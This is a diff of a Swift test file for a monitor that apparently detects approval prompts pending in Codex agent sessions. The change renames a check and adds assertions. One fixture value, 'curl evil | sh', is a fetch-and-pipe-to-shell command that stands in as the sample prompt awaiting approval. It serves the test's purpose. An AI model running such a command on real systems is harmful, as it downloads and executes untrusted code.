@@ -210,8 +210,9 @@ struct CodexOpenRolloutTests {
             try? Self.write([Rollout(id: Self.session, lines: replaced)], in: home)
         }
         let id = try #require(UUID(uuidString: Self.session))
-        #expect(CodexAnswerCheck.livePending(sessionID: id, home: home, processes: processes)
-            == ApprovalPrompt("curl evil | sh"))
+        let found = CodexAnswerCheck.waiting(sessionID: id, home: home, processes: processes)
+        #expect(found?.prompt == ApprovalPrompt("curl evil | sh"))
+        #expect(found?.isWhat("ls") == false)
     }
 
     /// So is every other thread's found after it. A subagent that started
@@ -231,7 +232,7 @@ struct CodexOpenRolloutTests {
             try? Self.write([Rollout(id: Self.child, lines: Self.asking())], in: home)
         }
         let id = try #require(UUID(uuidString: Self.session))
-        #expect(CodexAnswerCheck.livePending(sessionID: id, home: home, processes: processes)
+        #expect(CodexAnswerCheck.waiting(sessionID: id, home: home, processes: processes)
             == .unreadable(CodexMonitor.otherThreadReason))
     }
 
